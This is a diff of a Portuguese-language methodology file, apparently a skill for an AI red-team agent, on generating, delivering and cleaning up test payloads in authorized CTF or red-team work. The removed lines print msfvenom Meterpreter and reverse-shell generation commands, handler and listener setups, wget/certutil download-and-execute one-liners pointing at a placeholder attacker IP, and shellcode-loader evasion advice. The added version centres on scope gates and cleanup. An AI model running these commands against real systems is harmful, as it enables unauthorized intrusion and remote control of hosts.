@@ -1,253 +1,138 @@
 ---
 name: payload-delivery
 description: >
-  Planeje geração, entrega e validação de payload de teste em CTF ou red team
-  autorizado, com listener, formato e limpeza. Para analisar amostra suspeita use
-  malware-analysis; após acesso confirmado use post-exploitation.
+  Planeje geração, entrega e validação de payload de teste com vetor de execução já
+  provado em CTF ou red team autorizado: listener, formato e limpeza. Amostra suspeita
+  vai para malware-analysis; após a sessão use post-exploitation.
 ---
 
-# Payload Delivery Skill
+# Payload Delivery
 
-Guia de metodologia para a cadeia **gerar → entregar → executar → receber** um payload em um host que
-você está autorizado a atacar (CTF, laboratório, pentest com escopo e ROE). O foco é operacional e de
-decisão: qual formato de payload para qual alvo, como montar o handler, como entregar e como validar a
-execução. Usa frameworks públicos consagrados (Metasploit, Sliver). **Não** há aqui código de malware
-inédito nem evasão voltada a uso malicioso — só o que um operador de red team usa dentro de um escopo.
-
-Pré-condição ética e legal: só gere e execute payload contra alvo com autorização explícita. Os limites
-são os de `docs/engagement-contract.md`. Fora de escopo, pare.
-
-Registre no contrato do engajamento o hash do artefato, destino, listener,
-janela e remoção prevista. Encerre o handler e confirme a limpeza do alvo ao
-fim da prova; ver `docs/engagement-contract.md`.
-
----
+Planeja a cadeia gerar → escutar → entregar → executar → limpar para obter sessão num host em que já
+existe um vetor de execução confirmado. Usa só frameworks públicos de teste; não desenvolve malware
+nem técnica cujo propósito seja furtividade fora do escopo, dano ou disseminação.
 
 ## Quando usar e quando não usar
 
-**Use** quando já existe um vetor de execução num host em escopo (RCE, upload, SSH, tarefa) e falta
-planejar a cadeia: formato do payload de teste, listener, entrega, validação do callback e limpeza.
-Inclui replanejar quando um controle (antivírus, egress) barrou a tentativa anterior.
-
-**Não use:**
+**Use** quando já existe vetor de execução num host em escopo (RCE, upload executável, SSH, tarefa) e
+falta a sessão: formato do payload, listener, entrega, validação do callback e limpeza. Inclui
+replanejar quando um controle (antivírus, egress) barrou a tentativa anterior.
 
 | Situação | Vai para |
 |---|---|
 | Arquivo suspeito a classificar (o que faz, família, IOCs) | `malware-analysis` |
+| Ainda não há vetor de execução, ou falta provar a execução com marcador ou comando inócuo | `web-exploitation`, `php-exploitation` ou a skill que abre o acesso |
 | Sessão já obtida: impacto, credenciais, movimento lateral | `post-exploitation` |
-| Ainda não há vetor de execução no alvo | `web-exploitation`, `progression` ou a skill que abre o acesso |
 | Elevar privilégio no host | `privesc-linux` ou `privesc-windows` |
 | O callback não chega por falta de rota entre alvo e atacante | `pivoting-tunneling` |
 | Escopo ou regras do exercício indefinidos | `engagement-recon` |
-
----
+| Nada funcionou e não há próximo passo | `progression` |
 
 ## Entrada exigida
 
 | Entrada | Se faltar |
 |---|---|
-| Autorização explícita para o alvo, com exploração e upload de artefato entre as técnicas permitidas, conforme `docs/engagement-contract.md` | Pare: fora de escopo não se gera nem se entrega payload; volte a `engagement-recon` |
-| Vetor de execução já confirmado no alvo (como o artefato vai rodar) | Pare: volte à skill que abre o acesso ou a `progression` |
-| Perfil do alvo: SO, arquitetura, egress, AV/EDR | Levante na etapa 3.1 antes de gerar |
-| Listener aprovado: IP e porta do seu host alcançáveis pelo alvo, dentro da janela | Sem rota: `pivoting-tunneling`; sem aprovação: pergunte |
-| Plano de limpeza escrito antes da entrega: caminho do artefato no alvo, hash, como remover, como encerrar handler e servidor de entrega | Escreva-o antes de entregar; sem plano de limpeza não entregue |
+| `engagements/<id>/contract.md` com o host nos ativos, exploração e envio de artefato em "Técnicas permitidas", e "Persistência e modificações" respondido | Pare: não se gera nem se entrega payload; volte a `engagement-recon` |
+| Vetor de execução confirmado, com a request ou o comando que executa (vem da skill anterior) | Pare: volte à skill que abre o acesso |
+| Perfil do alvo: SO, arquitetura, interpretadores presentes, egress, AV/EDR | Levante no passo 1, pelo vetor já existente |
+| Listener aprovado: IP e porta da máquina de ataque alcançáveis pelo alvo, dentro da janela ("Provas OOB e cloud") | Sem rota: `pivoting-tunneling`. Sem aprovação: pergunte |
+| Plano de limpeza escrito antes da entrega: caminho do artefato no alvo, hash, comando de remoção, como encerrar handler e servidor de entrega | Escreva antes; sem plano não entregue |
 
----
+## Fluxo de decisão
 
-## 1. Conceitos mínimos
+1. **Perfilar o alvo** pelo vetor existente: SO, arquitetura, como o artefato vai executar (upload e execução, interpretador presente, serviço que carrega biblioteca), portas de saída liberadas, AV/EDR.
+2. **Precisa de artefato?** Se há interpretador (`bash`, `python`, PowerShell) e o objetivo é só um shell, um comando de shell reversa de uma linha evita gravar arquivo: prefira. Artefato só quando o vetor exige arquivo ou o trabalho pede implante.
+3. **Escolher payload, estágio e transporte** (tabela em "Procedimento"). Staged ou stageless e TCP ou HTTPS são decisões separadas.
+4. **Escrever o plano de limpeza** e abrir as linhas na tabela de alterações do `log.md`: artefato (caminho, hash), servidor de entrega, handler.
+5. **Gerar.** Recurso: [geracao-handler-entrega.md](geracao-handler-entrega.md). Gate: passos 1 a 4 feitos.
+6. **Subir o handler antes de executar**, com o mesmo payload, `LHOST` e `LPORT` da geração. Mesmo recurso.
+7. **Entregar e executar** pelo vetor já confirmado. Gate: "Persistência e modificações" cobre gravar o arquivo naquele host. Mesmo recurso.
+8. **Callback chegou?** Sim: confirme o contexto (usuário, host, privilégio) e vá ao passo 10. Não: diagnostique uma hipótese por vez, nesta ordem: egress bloqueado → `LHOST`/`LPORT` ou payload do handler diferente do gerado → arquitetura → artefato removido por controle.
+9. **Bloqueado por controle** (AV apagou, egress negou): registre o controle como resultado. Nova tentativa com outro formato ou transporte só se o contrato inclui teste de eficácia do controle; senão pare aqui.
+10. **Limpar**: remover o artefato do alvo e conferir, encerrar o servidor de entrega; encerrar o handler, ou entregá-lo aberto e anotado à skill seguinte.
+11. **Registrar o veredito** e passar adiante.
 
-- **Payload vs listener/handler.** O payload roda no alvo; o handler escuta no seu host e recebe a
-  conexão. Staged (baixa o stage em 2 etapas, menor) vs stageless (tudo num artefato, mais robusto por
-  rede instável/NAT).
-- **Bind vs reverse.** Reverse shell (alvo conecta de volta a você) é o padrão: atravessa NAT/firewall
-  de saída. Bind (você conecta ao alvo) só quando há porta de entrada acessível.
-- **Formato segue o alvo.** O artefato precisa ser executável no contexto que você controla: `.exe`/`.dll`
-  no Windows, `.elf` no Linux, shellcode cru para injeção, ou script (`.ps1`, `.py`, `.sh`, macro) quando
-  há um interpretador disponível.
-- **Shell simples vs implante.** `nc`/shell reverso basta para CTF; um implante (Meterpreter, Sliver)
-  dá sessão com pós-exploração (upload, pivot, token) e sobrevive melhor.
-- **Catch antes de fire.** O handler sobe **antes** de o payload executar; senão a conexão se perde.
+Pedido parcial ("que formato uso?", "monte o handler") executa os passos 1 a 3, ou até o 6, sem tocar o alvo.
 
----
+## Regras e limites
 
-## 2. Ferramentas essenciais
+- **Só host nomeado.** Payload e handler são gerados para um host do contrato; nada é entregue por canal que alcance outros (compartilhamento amplo, e-mail, página pública).
+- **Prova de execução não é daqui.** Marcador de upload ou comando inócuo é da skill que achou o vetor; esta skill começa com o vetor provado e não deixa webshell como "entrega".
+- **Quem cria remove.** Artefato no alvo, entrada de cache de download, tarefa ou serviço criado para executar, servidor de entrega e handler entram no `log.md` quando criados e saem antes da passagem. Permanência só com motivo e prazo escritos.
+- **Sem persistência.** Tarefa agendada, serviço ou chave de inicialização para reexecutar o payload é persistência: exige item nominal em "Persistência e modificações" e é trabalho de `post-exploitation`.
+- **Migrar de processo é injeção em processo alheio.** Só com injeção em "Técnicas permitidas"; anote processo de origem e destino. Pode derrubar o processo de destino: não migre para processo de serviço crítico.
+- **Evasão mede o controle, não o contorna por contornar.** Sem item no contrato sobre teste de AV/EDR, o bloqueio encerra o ramo. Encoder do gerador não é evasão. Com o item, a mudança é de técnica de carregamento, e o resultado de cada tentativa (bloqueada ou não, por qual produto e versão, em que data) é o achado.
+- **Porta e protocolo do listener** são os aprovados; listener exposto além do necessário (todas as interfaces, sem janela) é superfície sua. Encerre ao fim.
+- **Pare** quando a sessão basta para a prova, ao primeiro sinal de instabilidade do alvo, ou no fim da janela.
 
-| Ferramenta | Uso |
+### Vereditos
+
+| Condição | Veredito | Estado no `log.md` |
+|---|---|---|
+| Plano feito, nada entregue (pedido parcial ou gate faltando) | Planejado | `suspeita` para "o vetor dá sessão", com o que falta |
+| Artefato entregue ou comando disparado, aguardando ou diagnosticando callback | Em diagnóstico | `em validação` |
+| Handler recebeu a conexão e um comando roda no contexto esperado | Sessão obtida | `confirmada`, com usuário, host e privilégio |
+| Controle identificado bloqueou (artefato removido, conexão negada), com a evidência do bloqueio | Bloqueado por controle | `descartada` para aquele formato e transporte; o controle entra como resultado positivo |
+| Sem callback e nenhuma hipótese do passo 8 confirmada; ferramenta falhou ao gerar; janela acabou | Sem resposta | `inconclusiva`, com as hipóteses já eliminadas |
+
+**Estado de verificação (2026-11-27).** `msfvenom`/`msfconsole`, `impacket-smbserver`, `python3 -m http.server`, `wget` e `socat` conferidos contra `--help` e listagens em 2026-11-26, sem gerar artefato. `não verificado`: nomes stageless e opções de escuta acrescentados em 2026-11-27, Sliver, `certutil`, `pwncat-cs`, callback. Detalhe em [ferramentas-verificacao.md](ferramentas-verificacao.md).
+
+## Procedimento: o que decide
+
+### Payload, estágio e transporte
+
+| Contexto de execução | Formato |
 |---|---|
-| `msfvenom` | Gerar payload em qualquer formato/arquitetura |
-| `msfconsole` (`exploit/multi/handler`) | Receber sessões Meterpreter/shell |
-| Sliver (`sliver-server`, `sliver-client`) | C2 público para red team: implantes, listeners, pivot |
-| `nc`/`ncat`, `socat` | Listener simples para shell reverso cru |
-| `rlwrap` | Dar histórico/edição ao shell recebido |
-| `python3 -m http.server`, `impacket-smbserver`, `certutil`/`wget`/`curl` | Entrega do artefato ao alvo |
-| `pwncat-cs` | Listener com upgrade automático de TTY e utilidades de pós-exploração |
+| Interpretador disponível e objetivo é shell | Comando de uma linha, sem artefato |
+| Windows, executável | `exe` |
+| Windows, carregado por serviço ou aplicação | `dll` |
+| Windows com PowerShell e sem gravar executável | script `psh` |
+| Linux, executável | `elf` |
+| Carregador próprio | `raw` (shellcode) |
 
-Instalação: Metasploit e msfvenom vêm no Kali; Sliver é release única do GitHub (BishopFox). Confirme a
-arquitetura do alvo (`x86`/`x64`/`arm`) antes de gerar.
+- **Staged × stageless é o nome do payload, não o transporte.** No Metasploit a barra separa estágios (`meterpreter/reverse_tcp`: stager pequeno que baixa o resto do handler) e o sublinhado indica artefato completo (`meterpreter_reverse_tcp`). O mesmo vale para `shell/reverse_tcp` e `shell_reverse_tcp`.
+- **Escolha stageless** quando a rede é instável, há proxy ou inspeção no caminho, ou o listener é um `nc` simples (staged só fala com o handler do framework). **Staged** só quando o vetor limita o tamanho do que se entrega.
+- **TCP × HTTPS** depende do egress observado no passo 1: use a porta e o protocolo que saem. HTTPS atravessa proxy; não é escolha de "parecer normal".
+- **Shell simples × implante**: shell cru basta para provar e para CTF; implante (Meterpreter, Sliver) só quando a etapa seguinte precisa de transferência de arquivo, túnel ou token.
+- **`LHOST`** é o endereço da interface por onde o alvo alcança a máquina de ataque (em VPN, o da interface de túnel), não o da rede local. Handler e artefato usam exatamente o mesmo payload: staged contra handler stageless não conecta.
 
-**Estado de verificação (2026-11-26).** `conferido` (opções batem com `--help` e com `msfvenom -l
-payloads` / `-l formats`, sem gerar artefato nem executar contra alvo) em Kali Rolling: `msfvenom` e
-`msfconsole` (Metasploit 6.5.7; payloads, formatos, `exploit/multi/handler` e `ExitOnSession` existem),
-`impacket-smbserver` (impacket 0.13.1, `-smb2support`), `python3 -m http.server` (3.14), `wget` 1.25.0,
-`socat` 1.8.1.3. `não instalado` no sistema de conferência: `ncat` (há o `nc` tradicional, que aceita
-`-lvnp`), `rlwrap`, `pwncat-cs`, Sliver. `não verificado`: `certutil` (Windows), os comandos do Sliver
-e a entrega e o callback contra alvo. Em outro sistema ou versão, confira `--help` antes de usar.
+### Diagnóstico sem callback
 
----
-
-## 3. Metodologia
-
-### 3.1 Etapa 1 — perfilar o alvo
-Antes de gerar qualquer coisa, responda: SO e arquitetura? Como o artefato vai **executar** (upload+run,
-interpretador presente, serviço que carrega DLL)? Há egress para o seu host (porta/protocolo de saída
-liberado)? AV/EDR presente? As respostas definem formato, protocolo e se precisa evasão.
-
-### 3.2 Etapa 2 — escolher payload e formato
-
-| Alvo / contexto | Formato típico (msfvenom `-f` / payload) |
+| Hipótese | Como testar sem trocar o resto |
 |---|---|
-| Windows executável | `-f exe` / `windows/x64/meterpreter/reverse_tcp` |
-| Windows, carregado por serviço/app | `-f dll` |
-| Windows com PowerShell | `-f psh`/`psh-reflection` ou payload `.ps1` |
-| Linux executável | `-f elf` / `linux/x64/meterpreter/reverse_tcp` |
-| Injeção em processo / loader próprio | `-f raw` (shellcode) ou `-f c`/`-f py` |
-| Web app com upload/RCE | webshell ou reverse shell em script (ver `web-exploitation`) |
+| Egress | Pelo vetor, um pedido simples do alvo à porta do listener (`curl`, `nc -z`, `Test-NetConnection`); nada chega = egress ou rota |
+| Parâmetros | Comparar payload, `LHOST` e `LPORT` do artefato com os do handler |
+| Arquitetura | Conferir a do processo que executa, não só a do SO |
+| Controle | O artefato ainda existe no caminho? Há evento do AV? |
 
-Prefira **stageless** (`_reverse_tcp` vs `reverse_https` staged) em rede instável; prefira `https` quando
-precisa parecer tráfego normal e atravessar inspeção.
+## Critério de saída
 
-### 3.3 Etapa 3 — gerar (exemplos padrão)
+- O `log.md` tem: hash do artefato, payload e formato, `LHOST`/`LPORT`, método de entrega, caminho no alvo, horário, e o veredito com estado.
+- O servidor de entrega foi encerrado; o handler foi encerrado ou entregue aberto e anotado.
+- O artefato foi removido do alvo e a remoção conferida (listar o caminho); permanência registrada com motivo e prazo.
+- **Pedido parcial**: basta o plano (perfil, payload, estágio, transporte, limpeza) registrado como planejado; nenhuma linha de alteração aberta.
+- Saia antes no fim da janela, em instabilidade do alvo ou quando a sessão já provou o que o contrato pede.
 
-```
-# Windows exe, Meterpreter reverse TCP
-msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=<ip> LPORT=443 -f exe -o payload.exe
+## Próxima skill
 
-# Linux elf
-msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=<ip> LPORT=443 -f elf -o payload.elf
+| Resultado | Vai para | Entrega |
+|---|---|---|
+| Sessão obtida | `post-exploitation` | Sessão, contexto de usuário, handler aberto anotado, alterações pendentes |
+| Sessão de usuário comum e a pergunta é elevar | `privesc-linux` ou `privesc-windows` | O mesmo |
+| Sem callback por falta de rota | `pivoting-tunneling` | Teste de egress feito e resultado |
+| Bloqueado por controle, sem alternativa no escopo | `report-retest` | Evidência do bloqueio |
+| O vetor deixou de executar ou nunca executou | `web-exploitation` ou a skill do vetor | O que foi tentado |
+| Trabalho travado | `progression` | Hipóteses eliminadas |
 
-# Shellcode cru para um loader próprio
-msfvenom -p windows/x64/shell_reverse_tcp LHOST=<ip> LPORT=443 -f raw -o sc.bin
-```
+## Recursos
 
-`LHOST` é o IP onde **seu** handler escuta (na VPN do engajamento, use o IP da `tun`). Confirme com
-`ip a`.
-
-### 3.4 Etapa 4 — subir o handler (antes de executar)
-
-```
-# Meterpreter
-msfconsole -q -x "use exploit/multi/handler; set payload windows/x64/meterpreter/reverse_tcp; \
-  set LHOST <ip>; set LPORT 443; set ExitOnSession false; run -j"
-
-# Shell cru
-ncat -lvnp 443        # ou: pwncat-cs -lp 443
-```
-
-Com Sliver: `profiles new` + `generate` para o implante, `http`/`mtls` listener, sessão aparece no
-`sliver-client`.
-
-### 3.5 Etapa 5 — entregar e executar
-Entrega é só transporte do arquivo até o alvo, usando o acesso que você já tem (RCE web, SSH, SMB, share):
-
-```
-# servir
-python3 -m http.server 80            # ou impacket-smbserver share . -smb2support
-# baixar no alvo (exemplos por SO)
-# Windows: certutil -urlcache -f http://<ip>/payload.exe payload.exe  &  .\payload.exe
-# Linux:   wget http://<ip>/payload.elf -O /tmp/p; chmod +x /tmp/p; /tmp/p
-```
-
-A execução depende do vetor que te deu acesso (comando via RCE, tarefa agendada, serviço). Não há "truque"
-universal — é o degrau que `progression` e as skills de privesc já abriram.
-
-### 3.6 Etapa 6 — estabilizar a sessão
-Shell cru → TTY interativo (`pwncat` faz sozinho; manual: `python3 -c 'import pty;pty.spawn("/bin/bash")'`,
-depois `stty raw -echo; fg`). Com Meterpreter/Sliver, migre para processo estável e siga para
-`post-exploitation`.
-
----
-
-## 4. Noções de evasão (o mínimo honesto para o teste)
-
-Evasão aqui é para **medir** a eficácia do controle no engajamento, não para distribuir malware.
-
-- **Encoders do msfvenom (`-e`) não são AV bypass.** `shikata_ga_nai` ofusca bytes, mas assinaturas
-  modernas pegam o stub. Não confie neles como evasão.
-- **O que realmente muda o jogo** é a técnica de carregamento (shellcode runner próprio, execução em
-  memória) e a reputação do binário — assunto de OSEP. Para o laboratório, gere um loader simples em
-  C/C#/Go que leia o shellcode de `-f raw`; isso é padrão de curso de red team.
-- **Formato "limpo":** payload `https` stageless costuma passar melhor que `exe` staged em TCP.
-- Se o objetivo é só CTF, evasão geralmente é desnecessária — não gaste tempo nisso antes de precisar.
-
-Não implemente nem oriente técnicas cujo propósito seja persistência furtiva fora do escopo, dano, ou
-disseminação. Isso sai do que uma skill cobre.
-
----
-
-## 5. Critério de saída
-
-Saia quando houver um veredito (um dos três abaixo) e todas as condições seguintes:
-
-- O registro de evidência tem hash do artefato, payload e formato, `LHOST`/`LPORT`, método de entrega,
-  caminho no alvo e horário.
-- O servidor de entrega (`http.server`, `smbserver`) foi encerrado; o handler foi encerrado, ou a
-  sessão foi entregue à skill seguinte com o handler anotado como ainda aberto.
-- O artefato foi removido do alvo e a remoção foi conferida (listar o caminho), ou a permanência está
-  registrada com motivo e prazo.
-- Pare também quando a prova já for suficiente, no primeiro sinal de instabilidade do alvo ou no fim
-  da janela.
-
-**Vereditos:**
-
-- **Sessão obtida**: handler recebeu a conexão, você executa comandos no contexto esperado. Registre
-  usuário, host, integridade/privilégio.
-- **Payload entregue mas sem callback**: diagnostique em ordem — egress bloqueado? LHOST/LPORT errados?
-  arquitetura incompatível? AV matou o artefato? (teste cada hipótese, não troque tudo de uma vez).
-- **Bloqueado por controle**: documente como finding (o controle funcionou) e tente vetor/formato
-  alternativo dentro do escopo.
-
----
-
-## 6. Fluxo resumido
-
-1. Perfilar alvo (SO, arch, egress, como executa, AV).
-2. Escolher payload + formato + protocolo.
-3. Gerar com msfvenom/Sliver.
-4. Subir o handler **primeiro**.
-5. Entregar e executar pelo vetor já conquistado.
-6. Estabilizar a sessão.
-7. Limpar: remover o artefato, encerrar servidor de entrega e handler, registrar (seção 5).
-
----
-
-## 7. Armadilhas e erros comuns
-
-- **Executar antes de subir o handler** — a primeira conexão (e às vezes a única) se perde.
-- **LHOST errado** — usar IP da interface errada (LAN em vez da `tun` da VPN) é a falha nº 1 de "não
-  recebi shell".
-- **Arquitetura trocada** — payload x64 em processo x86 (ou vice-versa) não roda; confira.
-- **Confiar em encoder como AV bypass** — não é.
-- **Shell cru sem TTY** — `sudo`, `ssh`, editores e Ctrl-C quebram; estabilize cedo.
-- **Gerar fora de escopo** — payload contra alvo não autorizado não se justifica em nenhuma hipótese.
-
----
-
-## 8. Próxima skill
-
-- Sessão obtida e estabilizada: `post-exploitation`.
-- Sessão de usuário comum e a pergunta é elevar: `privesc-linux` ou `privesc-windows`.
-- Sem callback por falta de rota ou egress: `pivoting-tunneling`.
-- Bloqueado por controle e sem alternativa dentro do escopo: registre o finding e vá a `report-retest`;
-  se o trabalho travou, `progression`.
-
----
+- [geracao-handler-entrega.md](geracao-handler-entrega.md) — abra nos passos 5 a 7 e 10: comandos de geração, handler, entrega, estabilização e remoção, por SO.
+- [ferramentas-verificacao.md](ferramentas-verificacao.md) — abra para escolher ferramenta e para o estado de verificação por opção.
 
 ## Referências
 
-- [Offensive Security — msfvenom](https://docs.metasploit.com/docs/using-metasploit/basics/how-to-use-msfvenom.html)
-- [Metasploit Unleashed](https://www.offsec.com/metasploit-unleashed/)
-- [Sliver C2 — wiki](https://sliver.sh/docs)
-- [HackTricks — Shells / Reverse Shell](https://book.hacktricks.xyz/generic-methodologies-and-resources/shells/full-ttys)
-- [PayloadsAllTheThings — Reverse Shell Cheat Sheet](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)
-- Skills correlatas: `progression`, `post-exploitation`, `privesc-linux`,
-  `privesc-windows`, `web-exploitation`, `malware-analysis`.
+Consultadas em 2026-11-26.
+
+- [Metasploit, msfvenom](https://docs.metasploit.com/docs/using-metasploit/basics/how-to-use-msfvenom.html)
+- [Sliver, documentação](https://sliver.sh/docs)
+- `docs/engagement-contract.md` — modelo do contrato, do `log.md` e dos cinco estados.
